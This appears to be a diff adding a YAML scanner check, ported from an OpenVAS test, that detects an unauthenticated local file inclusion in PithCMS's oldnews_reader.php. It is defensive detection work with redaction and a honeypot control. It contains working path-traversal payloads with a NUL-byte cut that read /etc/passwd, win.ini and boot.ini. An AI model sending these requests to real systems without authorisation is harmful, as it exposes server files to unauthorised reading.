@@ -1,0 +1,273 @@
+# PithCMS oldnews_reader.php "lang" local file inclusion
+#
+# PithCMS 0.9.5 and earlier passes the lang parameter of oldnews_reader.php to a
+# file include with no filtering and needs no login. "../" sequences leave the
+# intended folder and a NUL byte (%00) cuts off the suffix the script appends on
+# PHP < 5.3.4 with magic_quotes_gpc off, so any file the web server user can read
+# is included and printed in the reply.
+#
+# Detection (benign, read-only): <dir>/oldnews_reader.php must answer 200 (the
+# folder is /cms, /PithCMS or the web root); then GET
+#   <dir>/oldnews_reader.php?lang=<12 x ../>etc/passwd%00
+# and match the CONTENT of /etc/passwd; when the page answers 200 but no passwd
+# line comes back, the Windows files windows/win.ini, then boot.ini.
+# QoD 75 (response analysis). %00 in the query goes out verbatim through
+# http_request.
+#
+# Improvements over the source check:
+#   - A control request (same parameter, a path in an absent random directory
+#     that still ends with the file that hit) must come back WITHOUT any of
+#     these files; a blanket responder or honeypot is not reported (fail-closed:
+#     no control reply -> no finding, and the control must get the same HTTP
+#     status as the probe).
+#   - Windows files (win.ini, boot.ini) are tried when /etc/passwd is absent.
+#   - The account name (unless "root"), password field and gecos of the uid-0
+#     line are redacted before they reach the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_PithCMS_40926.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.100689, GPL-2.0-only).
+uid: c3a1f0d4-7b52-4e86-9d17-62e8a4b05f39
+name: "PithCMS oldnews_reader.php lang Local File Inclusion"
+description: |
+  Tests PithCMS (0.9.5 and earlier) for the unauthenticated local file inclusion
+  in oldnews_reader.php, which includes the file named by the lang parameter
+  without checking it. The feed first requests oldnews_reader.php under the
+  usual folder locations (/cms, /PithCMS, the web root) and only goes on when the
+  script answers 200. It then requests it with lang set to a ../ sequence ending
+  in etc/passwd and a NUL byte (%00) that cuts off the suffix and, when no passwd
+  content comes back, windows/win.ini and then boot.ini. The content of the file
+  in the reply confirms the inclusion. The NUL-byte cut only works on PHP before
+  5.3.4 with magic_quotes_gpc off, so installs on newer PHP are not reported. A
+  control request for an absent random file through the same parameter must not
+  return any of these files, so a server that serves the same content on every
+  request is not reported. Only world-readable system files are read. The
+  account name (unless root), password field and gecos of the uid-0 line are
+  redacted from the evidence.
+cves: []
+severity: low
+category: file-read
+confidence_base: 0.30
+tags: [pithcms, cms, php, lfi, local-file-inclusion, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2010/gb_PithCMS_40926.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/40926"
+
+steps:
+  # ── Loop group: every following step runs once per PithCMS folder location.
+  # Each pass resets the values it reads, so nothing is left over.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/cms", "/PithCMS", ""]
+
+  - id: init-page-ok
+    action: set_var
+    var_name: page_ok
+    var_value: false
+
+  - id: init-index-r
+    action: set_var
+    var_name: index_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-bootini-r
+    action: set_var
+    var_name: bootini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # ── Gate: the script must exist (200); the control below keeps a server
+  # that answers every path from being reported ─────────────────────
+  - id: fingerprint
+    action: http_request
+    method: GET
+    path: "{{dir}}/oldnews_reader.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: index_r
+
+  - id: fingerprint-match
+    action: match
+    source: index_r.status
+    pattern: "^200$"
+    condition: "index_r.status != 0"
+    on_match:
+      set_vars:
+        page_ok: true
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/oldnews_reader.php?lang=../../../../../../../../../../../../etc/passwd%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "page_ok"
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Windows: windows/win.ini, then boot.ini (older Windows) — only when the
+  # script answered (200) and the Linux read gave nothing ───────────────────
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/oldnews_reader.php?lang=../../../../../../../../../../../../windows/win.ini%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  - id: read-bootini
+    action: http_request
+    method: GET
+    path: "{{dir}}/oldnews_reader.php?lang=../../../../../../../../../../../../boot.ini%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && win_file == "" && passwd_r.status == 200'
+    store_as: bootini_r
+
+  - id: bootini-content
+    action: match
+    source: bootini_r.body
+    pattern: "(?i)\\[boot loader\\]"
+    condition: 'lin_proof == "" && win_file == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "boot.ini"
+
+  # ── Control: same parameter, absent random file — must NOT carry a file ──
+  # The absent path sits in a random missing directory but still ENDS with
+  # the file that hit (etc/passwd, windows/win.ini or boot.ini) and the NUL
+  # byte, so a honeypot that keys a fake file on that name or path suffix
+  # answers it too.
+  - id: control-path
+    action: script
+    code: |
+      let f = if lin_proof != "" { "etc/passwd" } else { win_file };
+      "../../../../../../../../../../../../noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/oldnews_reader.php?lang={{ctrl_path}}%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\]|\\[boot loader\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered and stayed clean) ─────────────────────────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "PithCMS oldnews_reader.php lang Local File Inclusion"
+        description: "An unauthenticated request to oldnews_reader.php with the lang parameter set to a ../ sequence ending in etc/passwd and a NUL byte returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw includes any other file the web server user can read, such as configuration files, and runs any PHP code found in an included file."
+        remediation: "Upgrade PithCMS past 0.9.5 or make oldnews_reader.php accept only a known language name in the lang parameter, and run PHP 5.3.4 or later, which no longer cuts paths at a NUL byte."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{dir}}/oldnews_reader.php?lang=../../../../../../../../../../../../etc/passwd%00 returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-windows
+    action: match
+    source: win_file
+    pattern: "^(windows/win\\.ini|boot\\.ini)$"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "PithCMS oldnews_reader.php lang Local File Inclusion"
+        description: "An unauthenticated request to oldnews_reader.php with the lang parameter set to a ../ sequence ending in a Windows system file and a NUL byte returned that file's content, while the same request for an absent file did not. The same flaw includes any other file the web server user can read, such as configuration files, and runs any PHP code found in an included file."
+        remediation: "Upgrade PithCMS past 0.9.5 or make oldnews_reader.php accept only a known language name in the lang parameter, and run PHP 5.3.4 or later, which no longer cuts paths at a NUL byte."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{dir}}/oldnews_reader.php?lang=../../../../../../../../../../../../{{win_file}}%00 returned the content of {{win_file}}; control for an absent file returned no file content"
+      stop: true
